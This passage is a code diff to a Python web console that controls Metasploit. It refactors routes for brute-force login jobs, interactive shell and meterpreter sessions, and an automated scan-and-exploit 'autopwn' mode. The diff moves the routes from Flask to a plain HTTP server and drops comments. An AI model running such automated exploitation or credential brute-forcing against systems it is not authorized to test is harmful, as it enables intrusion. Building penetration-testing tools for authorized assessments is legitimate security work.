         if not lhost:
             return None, "blocked", "could not derive LHOST"
-        # core targeting
         _set_opt(exploit, "RHOSTS", ip)
         _set_opt(exploit, "RHOST", ip)
         if port:
@@ -997,7 +1104,6 @@ def _manual_fire(host, ip, module, port, payload_name, options):
         _set_opt(payload, "LPORT", int(lport))
         if "SRVHOST" in exploit.options:
             _set_opt(exploit, "SRVHOST", lhost)
-        # operator-supplied options (TARGETURI, USERNAME, TARGET, ...)
         bad = []
         for k, v in (options or {}).items():
             if k in ("RHOSTS", "RHOST", "RPORT", "LHOST", "LPORT"):
@@ -1059,7 +1165,6 @@ def _mk_session(sid, module, payload, port, info):
 
 
 def _set_opt(mod, key, val):
-    """Set one module option if declared. Returns True if it took."""
     try:
         if key not in set(mod.options):
             return False
@@ -1070,29 +1175,29 @@ def _set_opt(mod, key, val):
         return False
 
 
-# -- brute ------------------------------------------------------------------
+# ===========================================================================
+# Routes - brute
+# ===========================================================================
 
-@app.route("/api/brute", methods=["POST"])
-@require_token
-def api_brute():
+@route("POST", r"/api/brute")
+def r_brute(req):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
-    body = request.get_json(force=True, silent=True) or {}
+        return JSON({"error": "engine not connected"}, 409)
+    body = req.json()
     ip = (body.get("ip") or "").strip()
     port = int(body.get("port") or 0)
     service = (body.get("service") or "").strip()
     module = (body.get("module") or "").strip() or login_module_for(service, port)
     if not ip or not module:
-        return jsonify({"error": "ip and a login module required (none maps to "
-                                 "this service)"}), 400
+        return JSON({"error": "ip and a login module required (none maps to "
+                              "this service)"}, 400)
     user_file = (body.get("user_file") or "").strip()
     pass_file = (body.get("pass_file") or "").strip()
     job = APP.new_job("brute", f"brute {module} @ {ip}:{port}")
-    t = threading.Thread(target=_brute_worker,
-                         args=(job, ip, port, service, module, user_file,
-                               pass_file), daemon=True)
-    t.start()
-    return jsonify({"ok": True, "job": job.dict()})
+    threading.Thread(target=_brute_worker,
+                     args=(job, ip, port, service, module, user_file, pass_file),
+                     daemon=True).start()
+    return JSON({"ok": True, "job": job.dict()})
 
 
 def _brute_worker(job, ip, port, service, module, user_file, pass_file):
@@ -1121,114 +1226,104 @@ def _brute_worker(job, ip, port, service, module, user_file, pass_file):
         APP.tick()
 
 
-# -- sessions ---------------------------------------------------------------
+# ===========================================================================
+# Routes - sessions
+# ===========================================================================
 
-@app.route("/api/sessions")
-@require_token
-def api_sessions():
+@route("GET", r"/api/sessions")
+def r_sessions(req):
     if not _engine_ready():
-        return jsonify({"sessions": []})
+        return JSON({"sessions": []})
     try:
         raw = APP.msf.session_list()
     except Exception as e:
-        return jsonify({"error": str(e)}), 500
+        return JSON({"error": str(e)}, 500)
     out = []
     for sid, meta in raw.items():
         peer = str(meta.get("tunnel_peer") or "")
         ip = (meta.get("session_host") or meta.get("target_host")
               or (peer.rsplit(":", 1)[0] if ":" in peer else peer))
         out.append({
-            "session_id": str(sid),
-            "type": str(meta.get("type", "")),
-            "ip": str(ip or ""),
-            "module": meta.get("via_exploit") or "",
+            "session_id": str(sid), "type": str(meta.get("type", "")),
+            "ip": str(ip or ""), "module": meta.get("via_exploit") or "",
             "payload": (meta.get("via_payload") or "").replace("payload/", ""),
             "info": str(meta.get("info", "")),
         })
     out.sort(key=lambda s: _int_or(s["session_id"]))
-    return jsonify({"sessions": out})
+    return JSON({"sessions": out})
 
 
-@app.route("/api/session/<sid>/read", methods=["POST"])
-@require_token
-def api_session_read(sid):
+@route("POST", r"/api/session/(?P<sid>[^/]+)/read")
+def r_sess_read(req, sid):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
+        return JSON({"error": "engine not connected"}, 409)
     with APP.session_lock(sid):
         handle, stype = APP.msf.session_handle(sid)
         if handle is None:
-            return jsonify({"error": f"session {sid} not attachable "
-                                     f"(type {stype or 'unknown'})",
-                            "type": stype}), 400
+            return JSON({"error": f"session {sid} not attachable "
+                                  f"(type {stype or 'unknown'})", "type": stype}, 400)
         try:
-            if stype == "meterpreter":
-                out = ""
-            else:
-                from msf import _shell_read
-                out = _shell_read(handle)
+            out = "" if stype == "meterpreter" else _shell_read(handle)
         except Exception as e:
-            return jsonify({"error": str(e)}), 500
-    return jsonify({"type": stype, "data": out})
+            return JSON({"error": str(e)}, 500)
+    return JSON({"type": stype, "data": out})
 
 
-@app.route("/api/session/<sid>/write", methods=["POST"])
-@require_token
-def api_session_write(sid):
+@route("POST", r"/api/session/(?P<sid>[^/]+)/write")
+def r_sess_write(req, sid):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
-    body = request.get_json(force=True, silent=True) or {}
-    cmd = body.get("cmd", "")
+        return JSON({"error": "engine not connected"}, 409)
+    cmd = req.json().get("cmd", "")
     with APP.session_lock(sid):
         handle, stype = APP.msf.session_handle(sid)
         if handle is None:
-            return jsonify({"error": f"session {sid} not attachable "
-                                     f"(type {stype or 'unknown'})"}), 400
+            return JSON({"error": f"session {sid} not attachable "
+                                  f"(type {stype or 'unknown'})"}, 400)
         try:
             if stype == "meterpreter":
                 out = handle.run_with_output(cmd + "\n", ["\n"])
             else:
-                from msf import _shell_read
                 handle.write(cmd + "\n")
                 time.sleep(0.4)
                 out = _shell_read(handle)
         except Exception as e:
-            return jsonify({"error": str(e)}), 500
-    return jsonify({"type": stype, "data": out})
+            return JSON({"error": str(e)}, 500)
+    return JSON({"type": stype, "data": out})
 
 
-@app.route("/api/session/<sid>/stop", methods=["POST"])
-@require_token
-def api_session_stop(sid):
+@route("POST", r"/api/session/(?P<sid>[^/]+)/stop")
+def r_sess_stop(req, sid):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
+        return JSON({"error": "engine not connected"}, 409)
     try:
         ok = APP.msf.session_stop(sid)
     except Exception as e:
-        return jsonify({"error": str(e)}), 500
+        return JSON({"error": str(e)}, 500)
     APP.tick()
-    return jsonify({"ok": ok})
+    return JSON({"ok": ok})
 
 
-# -- autopwn ----------------------------------------------------------------
+# ===========================================================================
+# Routes - autopwn
+# ===========================================================================
 
-@app.route("/api/autopwn/start", methods=["POST"])
-@require_token
-def api_autopwn_start():
+@route("POST", r"/api/autopwn/start")
+def r_autopwn_start(req):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
+        return JSON({"error": "engine not connected"}, 409)
     with APP.lock:
         if APP.autopwn_thread is not None and APP.autopwn_thread.is_alive():
-            return jsonify({"error": "an autopwn run is already in progress"}), 409
-    body = request.get_json(force=True, silent=True) or {}
+            return JSON({"error": "an autopwn run is already in progress"}, 409)
+    body = req.json()
     scope = (body.get("scope") or "").strip()
     if not scope:
-        return jsonify({"error": "scope required"}), 400
+        return JSON({"error": "scope required"}, 400)
     try:
         targets = _expand_scope(scope)
     except Exception as e:
-        return jsonify({"error": f"bad scope: {e}"}), 400
+        return JSON({"error": f"bad scope: {e}"}, 400)
     if not targets:
-        return jsonify({"error": "scope expanded to no targets"}), 400
+        return JSON({"error": "scope expanded to no targets"}, 400)
     opts = {
         "stop_at_first_session": bool(body.get("stop_at_first_session", False)),
         "min_rank": (body.get("min_rank") or "good"),
@@ -1241,7 +1336,7 @@ def api_autopwn_start():
     with APP.lock:
         APP.autopwn_thread = t
     t.start()
-    return jsonify({"ok": True, "job": job.dict(), "targets": len(targets)})
+    return JSON({"ok": True, "job": job.dict(), "targets": len(targets)})
 
 
 def _autopwn_worker(job, targets, opts):
@@ -1257,9 +1352,8 @@ def _autopwn_worker(job, targets, opts):
     run = RunState(mode="autopwn", checkpoint_path="vapt_run_checkpoint.json",
                    findings_path="vapt_findings.json")
     run.add_hosts(targets)
-    APP.run = run                      # the UI now renders the autopwn run
+    APP.run = run
     APP.tick()
-
     scfg = ScanConfig(nmap_path=APP.scfg.nmap_path,
                       full_ports=opts["full_ports"], mincvss=opts["mincvss"])
     scanner = Scanner(scfg, on_activity=APP.on_activity)
@@ -1276,8 +1370,7 @@ def _autopwn_worker(job, targets, opts):
         APP.run = prev_run
         return
     ocfg = OrchestratorConfig(
-        stop_at_first_session=opts["stop_at_first_session"],
-        keep_msfrpcd=True)             # never let teardown stop the shared daemon
+        stop_at_first_session=opts["stop_at_first_session"], keep_msfrpcd=True)
     orch = Orchestrator(run, scanner, client, APP.fw, msfd, ocfg)
     with APP.lock:
         APP.autopwn_orch = orch
@@ -1300,20 +1393,19 @@ def _autopwn_worker(job, targets, opts):
         APP.tick()
 
 
-@app.route("/api/autopwn/stop", methods=["POST"])
-@require_token
-def api_autopwn_stop():
+@route("POST", r"/api/autopwn/stop")
+def r_autopwn_stop(req):
     with APP.lock:
         orch = APP.autopwn_orch
     if orch is None:
-        return jsonify({"ok": False, "message": "no autopwn run in progress"})
+        return JSON({"ok": False, "message": "no autopwn run in progress"})
     try:
         orch._stop.set()
         APP.on_activity("phase", "autopwn stop requested; draining safely")
     except Exception as e:
-        return jsonify({"ok": False, "message": str(e)}), 500
-    return jsonify({"ok": True, "message": "stop requested; teardown will "
-                                           "restore the firewall and flush findings"})
+        return JSON({"ok": False, "message": str(e)}, 500)
+    return JSON({"ok": True, "message": "stop requested; teardown will restore "
+                                        "the firewall and flush findings"})
 
 
 # ===========================================================================
@@ -1326,8 +1418,7 @@ def _engine_ready():
 
 def _maybe_attacking(ip):
     try:
-        st = APP.run.get_state(ip)
-        if st == HostState.ANALYZED:
+        if APP.run.get_state(ip) == HostState.ANALYZED:
             APP.run.transition(ip, HostState.ATTACKING)
     except Exception:
         pass
@@ -1345,8 +1436,6 @@ def _finalize_host(ip):
 
 
 def _expand_scope(scope):
-    """Reuse the orchestrator's scope expansion (IPs, CIDRs, a-b ranges,
-    hostnames), so the console accepts exactly what the CLI does."""
     os.environ.setdefault(_REEXEC_SENTINEL, "1")
     from orchestrator import expand_targets
     specs = [s for s in scope.replace(",", " ").split() if s]
@@ -1360,9 +1449,8 @@ def _rank_num(rank):
 
 
 def _entry_cves(entry):
-    refs = entry.get("references") or entry.get("refs") or []
     out = []
-    for r in refs:
+    for r in entry.get("references") or entry.get("refs") or []:
         try:
             if str(r[0]).upper() == "CVE":
                 out.append("CVE-" + str(r[1]))
@@ -1408,8 +1496,8 @@ def _parse_args(argv):
         description="Browser control console for the Latchkey engine "
                     "(authorized use only)")
     p.add_argument("--host", default="127.0.0.1",
-                   help="address to bind the web console (default 127.0.0.1; "
-                        "use an SSH port-forward to reach it remotely)")
+                   help="address to bind the web console (default 127.0.0.1; use "
+                        "an SSH port-forward to reach it remotely)")
     p.add_argument("--port", type=int, default=8777,
                    help="web console port (default 8777)")
     p.add_argument("--token", default="",
@@ -1417,7 +1505,6 @@ def _parse_args(argv):
                         "when omitted (required unless --no-token)")
     p.add_argument("--no-token", action="store_true",
                    help="disable the token gate (only safe on a loopback bind)")
-    # msfrpcd wiring (mirrors the orchestrator flags)
     p.add_argument("--msf-host", default="127.0.0.1")
     p.add_argument("--msf-port", type=int, default=55553)
     p.add_argument("--msf-pass", default=None, help="else MSF_RPC_PASS / config")
@@ -1461,7 +1548,6 @@ def main(argv=None):
         ok, msg = APP.connect_engine()
         logger.info("engine connect: %s", msg)
 
-    # a light background ticker so the UI stays live even if an action forgets
     def _heartbeat():
         while True:
             time.sleep(2.0)
@@ -1472,11 +1558,8 @@ def main(argv=None):
     threading.Thread(target=_heartbeat, name="heartbeat", daemon=True).start()
 
     shown = args.host if args.host != "0.0.0.0" else "<this-host>"
-    url = f"http://{shown}:{args.port}/"
-    if _TOKEN:
-        url += f"?token={_TOKEN}"
-    banner = (f"\n  {TOOL} web console {VERSION}\n"
-              f"  open: {url}\n")
+    url = f"http://{shown}:{args.port}/" + (f"?token={_TOKEN}" if _TOKEN else "")
+    banner = f"\n  {TOOL} web console {VERSION}\n  open: {url}\n"
     if args.host == "127.0.0.1":
         banner += ("  (loopback bind; from a laptop/tablet run:  "
                    f"ssh -L {args.port}:127.0.0.1:{args.port} user@thisbox )\n")
@@ -1484,8 +1567,14 @@ def main(argv=None):
         banner += "  WARNING: bound off-loopback with no token gate.\n"
     print(banner, file=sys.stderr)
 
-    app.run(host=args.host, port=args.port, threaded=True, debug=False,
-            use_reloader=False)
+    httpd = ThreadingHTTPServer((args.host, args.port), Handler)
+    httpd.daemon_threads = True
+    try:
+        httpd.serve_forever()
+    except KeyboardInterrupt:
+        print("\nshutting down", file=sys.stderr)
+    finally:
+        httpd.server_close()
 
 
 if __name__ == "__main__":
